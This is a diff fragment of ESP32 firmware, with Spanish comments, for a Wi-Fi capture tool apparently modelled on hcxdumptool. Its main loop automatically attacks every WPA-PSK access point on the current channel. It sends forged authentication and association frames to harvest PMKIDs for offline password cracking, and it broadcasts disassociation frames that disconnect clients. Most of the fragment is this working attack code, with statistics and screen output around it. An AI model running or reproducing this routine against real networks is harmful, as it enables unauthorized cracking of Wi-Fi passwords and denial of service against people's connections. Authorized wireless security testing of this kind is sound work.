+        esp_err_t e = esp_wifi_set_channel(s_channel, WIFI_SECOND_CHAN_NONE);
+        if (e != ESP_OK) {
+            Serial.printf("set_channel(%d): %s\n", s_channel, esp_err_to_name(e));
+        }
+    }
+
+    /* ataque automático: auth + assoc (PMKID AP-less) + disassoc a APs PSK */
+    for (int i = 0; i < s_apCount; i++) {
+        ap_entry_t &ap = s_aps[i];
+        if (ap.channel != s_channel) continue;
+        if (!ap.is_psk) continue;
+        if (now - ap.last_attack < 2000) continue;
+        ap.last_attack = now;
+
+        uint8_t buf[160];
+        size_t n = hcxpcap::buildAuthReq(buf, ap.mac, s_attackClientMac);
+        esp_wifi_80211_tx(WIFI_IF_STA, buf, n, false);
+
+        n = hcxpcap::buildAssocReq(buf, ap.mac, s_attackClientMac, ap.essid, ap.essid_len);
+        esp_wifi_80211_tx(WIFI_IF_STA, buf, n, false);
+        s_apAtkCount++;
+
+        static const uint8_t bcast[6] = {0xff, 0xff, 0xff, 0xff, 0xff, 0xff};
+        n = hcxpcap::buildDisassoc(buf, bcast, ap.mac, 8);
+        esp_wifi_80211_tx(WIFI_IF_STA, buf, n, false);
+        s_cliAtkCount++;
+
+        char m[18] = {0};
+        macToStr(ap.mac, m);
+        Serial.printf("  ASSOC AP %s ch=%d ssid=%.*s\n", m, ap.channel, ap.essid_len, ap.essid);
+        Serial.printf("  DISASSOC CLI %s ch=%d\n", m, ap.channel);
+    }
+
+    /* resumen periódico (1/s): pps, cola, heap */
+    if (now - lastStats >= 1000) {
+        lastStats = now;
+        uint32_t pps = s_rxCount - lastRxCount;
+        lastRxCount = s_rxCount;
+        Serial.printf("[stats] ch=%d pkts=%u pps=%u bcn=%u prb=%u eap=%u drop=%u werr=%u tx=%u/%u "
+                      "q=%u heap=%u\n",
+                      s_channel, (unsigned)s_rxCount, (unsigned)pps,
+                      (unsigned)s_beaconCount, (unsigned)s_probeCount, (unsigned)s_eapolCount,
+                      (unsigned)s_dropped, (unsigned)s_writeErr, (unsigned)s_txOk, (unsigned)s_txFail,
+                      (unsigned)uxQueueMessagesWaiting(s_rxQueue),
+                      (unsigned)ESP.getFreeHeap());
+    }
+
+    /* status en pantalla (solo si está encendida) */
+    if (s_screenOn && (now - lastDraw >= 250)) {
+        lastDraw = now;
+        drawStatus();
+    }
+}
+/*===========================================================================*/
